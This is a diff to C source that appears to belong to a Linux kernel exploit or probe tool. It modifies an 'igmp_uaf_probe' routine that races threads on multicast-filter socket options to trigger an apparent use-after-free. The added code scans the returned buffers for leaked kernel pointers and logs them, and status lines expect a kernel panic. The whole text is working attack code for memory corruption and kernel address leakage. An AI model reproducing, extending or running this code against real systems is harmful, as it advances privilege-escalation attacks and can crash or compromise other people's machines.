@@ -3342,7 +3342,7 @@ struct av_group_filter {
 #define IGMAP_NSOCK 24
 #define IGMAP_NSRC 32
 static volatile int igmp_stop;
-static volatile unsigned long igmp_ops, igmp_reads;
+static volatile unsigned long igmp_ops, igmp_reads, igmp_kptrs;
 
 typedef struct {
     int fd;
@@ -3413,7 +3413,21 @@ static void *igmp_reader(void *arg)
         socklen_t rl = sizeof(gf) + IGMAP_NSRC * sizeof(struct sockaddr_storage);
         uint8_t *buf = calloc(1, rl);
         memcpy(buf, &gf, sizeof(gf));
-        getsockopt(cx->fd, IPPROTO_IP, MCAST_MSFILTER, buf, &rl);
+        int gr = getsockopt(cx->fd, IPPROTO_IP, MCAST_MSFILTER, buf, &rl);
+        // scan response for kernel pointers = reclaimed/stale node data
+        if (gr == 0) {
+            uint64_t *q = (uint64_t *)buf;
+            for (socklen_t k = 0; k + 8 <= rl; k += 8) {
+                uint64_t v = q[k / 8];
+                if ((v >> 40) == 0xFFFFFF || (v >> 44) == 0xFFFFF) {
+                    igmp_kptrs++;
+                    if (igmp_kptrs <= 8)
+                        log_line("[!] igmp: kptr %#llx in msfilter resp\n",
+                                 (unsigned long long)v);
+                    break;
+                }
+            }
+        }
         free(buf);
         igmp_reads++;
         usleep(2000);
@@ -3439,7 +3453,7 @@ static void igmp_uaf_probe(void)
     if (!n) { sum_line("igmp: no sockets"); return; }
 
     igmp_stop = 0;
-    igmp_ops = igmp_reads = 0;
+    igmp_ops = igmp_reads = igmp_kptrs = 0;
     pthread_t th[IGMAP_NSOCK + 8];
     int nth = 0;
     for (int i = 0; i < n; i++)
@@ -3449,14 +3463,14 @@ static void igmp_uaf_probe(void)
 
     for (int t = 0; t < 6 && !igmp_stop; t++) {
         sleep(5);
-        sum_line("igmp: t=%ds ops=%lu reads=%lu",
-                 (t + 1) * 5, igmp_ops, igmp_reads);
+        sum_line("igmp: t=%ds ops=%lu reads=%lu kptrs=%lu",
+                 (t + 1) * 5, igmp_ops, igmp_reads, igmp_kptrs);
     }
     igmp_stop = 1;
     for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
     for (int i = 0; i < n; i++) close(ctxs[i].fd);
-    sum_line("igmp: done ops=%lu reads=%lu - PANIC=hit",
-             igmp_ops, igmp_reads);
+    sum_line("igmp: done ops=%lu reads=%lu kptrs=%lu - PANIC=hit",
+             igmp_ops, igmp_reads, igmp_kptrs);
     log_line("[i] igmp: done\n");
 }
 
